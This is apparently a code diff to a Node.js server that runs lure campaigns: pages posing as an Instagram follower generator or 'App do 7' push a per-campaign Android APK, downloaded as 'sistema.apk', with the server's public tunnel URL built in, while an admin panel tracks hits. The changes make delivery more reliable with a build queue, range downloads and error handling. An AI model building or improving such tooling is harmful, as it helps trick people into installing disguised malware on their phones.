@@ -14,6 +14,7 @@ const CAMPAIGNS = path.join(DATA, 'campaigns.json');
 const HITS = path.join(DATA, 'hits.jsonl');
 const CONFIG = path.join(ROOT, 'config.json');
 const APKS = path.join(DATA, 'apk');
+const BUILD_TIMEOUT = 10 * 60 * 1000;
 
 const C = { r: '\x1b[0m', b: '\x1b[1m', d: '\x1b[2m', red: '\x1b[31m', yel: '\x1b[33m', cyn: '\x1b[36m', bgG: '\x1b[42m', bgB: '\x1b[44m' };
 
@@ -38,6 +39,7 @@ fs.mkdirSync(APKS, { recursive: true });
 let campaigns = {};
 let hits = [];
 const sse = new Set();
+const building = new Map();
 let tunnelProc = null;
 let publicUrl = null;
 try { campaigns = JSON.parse(fs.readFileSync(CAMPAIGNS, 'utf8')); } catch (e) { campaigns = {}; }
@@ -45,9 +47,17 @@ try { campaigns = JSON.parse(fs.readFileSync(CAMPAIGNS, 'utf8')); } catch (e) { 
 const save = () => fs.writeFileSync(CAMPAIGNS, JSON.stringify(campaigns, null, 2));
 
 function json(res, code, obj) {
+  if (res.writableEnded || res.destroyed) return;
   res.writeHead(code, { 'content-type': 'application/json; charset=utf-8', 'cache-control': 'no-store' });
   res.end(JSON.stringify(obj));
 }
+
+function texto(res, code, msg) {
+  if (res.writableEnded || res.destroyed) return;
+  res.writeHead(code, { 'content-type': 'text/plain; charset=utf-8', 'cache-control': 'no-store' });
+  res.end(msg);
+}
+
 function safeEq(a, b) {
   const x = Buffer.from(String(a || '')), y = Buffer.from(String(b || ''));
   if (!x.length || x.length !== y.length) return false;
@@ -144,7 +154,7 @@ const TIPOS = { '.js': 'text/javascript; charset=utf-8', '.css': 'text/css; char
 
 function arquivo(res, nome, tipo) {
   fs.readFile(path.join(PUBLIC, path.basename(nome)), (e, b) => {
-    if (e) { res.writeHead(404); return res.end('404'); }
+    if (e) return texto(res, 404, '404');
     res.writeHead(200, { 'content-type': tipo, 'cache-control': 'no-store' });
     res.end(b);
   });
@@ -201,14 +211,14 @@ async function hit(req, res) {
 const server = http.createServer(async (req, res) => {
   let url;
   try { url = new URL(req.url, 'http://' + (req.headers.host || 'localhost')); }
-  catch (e) { res.writeHead(400); return res.end(); }
+  catch (e) { return texto(res, 400, 'url invalida'); }
   const p = url.pathname;
   const parts = p.split('/').filter(Boolean);
 
   if (p === '/') { res.writeHead(302, { location: '/admin?k=' + cfg.adminKey }); return res.end(); }
 
   if (p === '/admin' || p === '/painel') {
-    if (!auth(url, req)) { res.writeHead(401); return res.end('chave invalida'); }
+    if (!auth(url, req)) return texto(res, 401, 'chave invalida');
     return arquivo(res, 'admin.html', TIPOS['.html']);
   }
   if (p === '/style.css') return arquivo(res, 'style.css', TIPOS['.css']);
@@ -257,9 +267,9 @@ const server = http.createServer(async (req, res) => {
 
   if (parts[0] === 'c' && parts[1]) {
     const camp = campaigns[parts[1]];
-    if (!camp) { res.writeHead(404); return res.end('campanha inexistente'); }
+    if (!camp) return texto(res, 404, 'campanha inexistente: ' + parts[1]);
     return fs.readFile(path.join(PUBLIC, 'card.html'), 'utf8', (e, html) => {
-      if (e) { res.writeHead(500); return res.end('erro'); }
+      if (e) return texto(res, 500, 'erro ao ler card.html');
       const inj = JSON.stringify({ id: camp.id, actions: camp.actions }).replace(/</g, '\\u003c');
       res.writeHead(200, { 'content-type': 'text/html; charset=utf-8', 'cache-control': 'no-store' });
       res.end(html.replace('__CAMP__', () => inj));
@@ -268,10 +278,10 @@ const server = http.createServer(async (req, res) => {
 
   if (parts[0] === 'd' && parts[1]) {
     const camp = campaigns[parts[1]];
-    if (!camp) { res.writeHead(404); return res.end('campanha inexistente'); }
+    if (!camp) return texto(res, 404, 'campanha inexistente: ' + parts[1]);
     const tpl = url.searchParams.get('t') === 'sete' ? 'sete' : 'seg';
     return fs.readFile(path.join(PUBLIC, 'install.html'), 'utf8', (e, html) => {
-      if (e) { res.writeHead(500); return res.end('erro'); }
+      if (e) return texto(res, 500, 'erro ao ler install.html');
       const txt = tpl === 'sete' ? 'App do 7' : 'Gerador de Seguidores';
       const ico = tpl === 'sete' ? '7' : 'IG';
       res.writeHead(200, { 'content-type': 'text/html; charset=utf-8', 'cache-control': 'no-store' });
@@ -284,30 +294,66 @@ const server = http.createServer(async (req, res) => {
 
   if (parts[0] === 'a' && parts[1] && parts[1].endsWith('.apk')) {
     const camp = parts[1].slice(0, -4);
-    if (!campaigns[camp]) { res.writeHead(404); return res.end('campanha inexistente'); }
+    if (!campaigns[camp]) return texto(res, 404, 'campanha inexistente: ' + camp);
+
     const apk = path.join(APKS, camp + '.apk');
     const marca = path.join(APKS, camp + '.base');
-    const base = publicUrl || 'http://127.0.0.1:' + cfg.port;
-    const atual = fs.existsSync(marca) ? fs.readFileSync(marca, 'utf8').trim() : '';
-    const servir = () => {
-      const st = fs.statSync(apk);
-      res.writeHead(200, {
+    const base = publicUrl || (req.headers.host ? 'http://' + req.headers.host : 'http://127.0.0.1:' + cfg.port);
+
+    const servir = (rq, rs) => {
+      if (!rs || rs.destroyed || rs.writableEnded) return;
+      if (!fs.existsSync(apk)) return texto(rs, 500, 'apk nao gerado');
+      let st;
+      try { st = fs.statSync(apk); } catch (e) { return texto(rs, 500, 'apk indisponivel'); }
+      const h = {
         'content-type': 'application/vnd.android.package-archive',
-        'content-length': st.size,
+        'accept-ranges': 'bytes',
+        'cache-control': 'no-store',
         'content-disposition': 'attachment; filename="sistema.apk"'
-      });
-      fs.createReadStream(apk).pipe(res);
+      };
+      let s = 0, e = st.size - 1, code = 200;
+      const m = /^bytes=(\d*)-(\d*)$/.exec(String(rq.headers.range || ''));
+      if (m && st.size) {
+        code = 206;
+        if (m[1]) s = Number(m[1]);
+        if (m[2]) e = Math.min(Number(m[2]), st.size - 1);
+        if (!m[1] && m[2]) { s = Math.max(st.size - Number(m[2]), 0); e = st.size - 1; }
+        if (s > e) { s = 0; e = st.size - 1; code = 200; }
+        if (code === 206) h['content-range'] = 'bytes ' + s + '-' + e + '/' + st.size;
+      }
+      h['content-length'] = e - s + 1;
+      rs.writeHead(code, h);
+      if (rq.method === 'HEAD') return rs.end();
+      const fluxo = fs.createReadStream(apk, { start: s, end: e });
+      fluxo.on('error', () => { try { rs.destroy(); } catch (x) {} });
+      rs.on('close', () => { try { fluxo.destroy(); } catch (x) {} });
+      fluxo.pipe(rs);
     };
-    if (fs.existsSync(apk) && atual === base) return servir();
+
+    const atual = fs.existsSync(marca) ? fs.readFileSync(marca, 'utf8').trim() : '';
+    if (fs.existsSync(apk) && atual === base) return servir(req, res);
+
+    const fila = building.get(camp);
+    if (fila) { fila.push({ req, res }); return; }
+
+    building.set(camp, []);
     console.log(C.d + 'compilando apk de ' + camp + ' (' + base + ')' + C.r);
-    return execFile('bash', [path.join(ROOT, 'build.sh'), camp, base], { cwd: ROOT, timeout: 240000 }, (err) => {
-      if (err || !fs.existsSync(apk)) { res.writeHead(500); return res.end('falha ao compilar: ' + (err && err.message)); }
-      servir();
+    return execFile('bash', [path.join(ROOT, 'build.sh'), camp, base], { cwd: ROOT, timeout: BUILD_TIMEOUT, killSignal: 'SIGKILL' }, (err) => {
+      const espera = building.get(camp) || [];
+      building.delete(camp);
+      if (err || !fs.existsSync(apk)) {
+        const msg = 'falha ao compilar: ' + (err ? (err.message || String(err)) : 'apk nao gerado');
+        console.log(C.red + msg + C.r);
+        texto(res, 500, msg);
+        for (const it of espera) texto(it.res, 500, msg);
+        return;
+      }
+      servir(req, res);
+      for (const it of espera) servir(it.req, it.res);
     });
   }
 
-  res.writeHead(404);
-  res.end('404');
+  texto(res, 404, '404');
 });
 
 function announce(u) {
